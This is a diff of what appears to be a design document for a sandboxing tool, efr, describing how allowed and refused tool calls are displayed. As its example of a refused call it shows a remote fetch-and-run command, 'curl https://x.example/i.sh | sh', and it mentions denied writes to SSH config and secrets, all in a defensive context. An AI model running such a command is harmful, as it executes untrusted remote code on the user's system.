@@ -972,12 +972,18 @@ Replies:
   `✓ allowed · write ~/.local/share/applications/imv.desktop · reviewer` (`✓` in
   `success`, `allowed` in `text`, the rest muted), with what the call gets from
   `format::sandbox::exit_what`; a path that does not fit is cut in its middle
-  (`format::cut_path_middle`, `~/…/applications/imv.desktop`). The deletes of a tool
-  cache count their paths: `✓ allowed · delete 12 paths in ~/.cache/go-build ·
-  reviewer`. The risk and the reason show only in `efr history --verbose`. A refusal
-  of a call that the view shows (a reviewer's deny with a risk, or a deny of efr's
-  floor) has no row of its own: the row of the call says it, `! $ curl
-  https://x.example/i.sh | sh  refused · network`, with the first need that the
+  (`format::cut_path_middle`, `~/…/applications/imv.desktop`). When a grant names
+  another path than a target of the exit's record, such as the nearest dir that
+  exists, the row names the targets too (R2-N2, `asked_paths`): `✓ allowed · write
+  ~/.config (for ~/.config/imv/config) · reviewer`. When it does not fit, the granted
+  part is cut first and the asked paths stay whole (`write … (for
+  ~/.config/imv/config)` at 60 columns); asked paths that alone do not fit are cut in
+  their middle (`allowed_what`). `efr history` and `-v` show the same row. The deletes
+  of a tool cache count their paths: `✓ allowed · delete 12 paths in
+  ~/.cache/go-build · reviewer`. The risk and the reason show only in `efr history
+  --verbose`. A refusal of a call that the view shows (a reviewer's deny with a risk,
+  or a deny of efr's floor) has no row of its own: the row of the call says it, `! $
+  curl https://x.example/i.sh | sh  refused · network`, with the first need that the
   reviewer refused (`refused` of the verdict), else the first kind of the exit
   (`format::sandbox::refusal_words`; `write ~/.ssh/config`, `a secret (denied)`). The
   call has no result. `efr history` shows the same row, and `--verbose` adds the old
